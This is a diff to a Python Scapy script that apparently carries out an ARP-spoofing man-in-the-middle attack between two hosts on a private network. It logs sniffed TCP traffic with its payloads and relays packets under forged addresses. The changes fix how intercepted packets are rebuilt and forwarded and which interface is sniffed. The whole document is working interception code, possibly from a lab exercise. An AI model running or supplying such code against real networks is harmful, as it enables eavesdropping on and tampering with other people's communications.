@@ -38,6 +38,7 @@ threading.Thread(target=arp_spoof_loop, daemon=True).start()
 
 def handle_client_packet(pkt):
     if pkt.haslayer(TCP) and pkt.haslayer(IP):
+        pkt_iface = getattr(pkt, "sniffed_on", None)
         src_mac = pkt[Ether].src
         dst_mac = pkt[Ether].dst
         src_ip = pkt[IP].src
@@ -49,14 +50,21 @@ def handle_client_packet(pkt):
         ack = pkt[TCP].ack
         payload = pkt[Raw].load if pkt.haslayer(Raw) else b""
         print(
-            f"{src_mac} {src_ip}:{sport} -> {dst_mac} {dst_ip}:{dport} seq={seq} ack={ack} [Flags: {flags}] payload: {payload}"
+            f"iface: {pkt_iface} | {src_mac} {src_ip}:{sport} -> {dst_mac} {dst_ip}:{dport} seq={seq} ack={ack} [Flags: {flags}] payload: {payload}"
         )
         if src_mac != MY_MAC and MY_MAC == pkt[Ether].dst:
             if src_ip == "10.0.0.3":
                 sendp(
                     Ether(src=MY_MAC, dst=CLIENT_MAC)
                     / IP(src="10.0.0.3", dst="10.0.0.2")
-                    / pkt[TCP],
+                    / TCP(
+                        sport=sport,
+                        dport=dport,
+                        seq=seq,
+                        ack=ack,
+                        flags=flags,
+                    )
+                    / Raw(load=payload),
                     iface=IFACE,
                 )
             if src_ip == "10.0.0.2":
@@ -79,9 +87,16 @@ def handle_client_packet(pkt):
                     sendp(
                         Ether(src=MY_MAC, dst=SERVER_MAC)
                         / IP(src="10.0.0.2", dst="10.0.0.3")
-                        / pkt[TCP],
+                        / TCP(
+                            sport=sport,
+                            dport=dport,
+                            seq=seq,
+                            ack=ack,
+                            flags=flags,
+                        )
+                        / Raw(load=payload),
                         iface=IFACE,
                     )
 
 
-sniff(filter="tcp", prn=handle_client_packet, store=0)
+sniff(filter="tcp", prn=handle_client_packet, store=0, iface=IFACE)
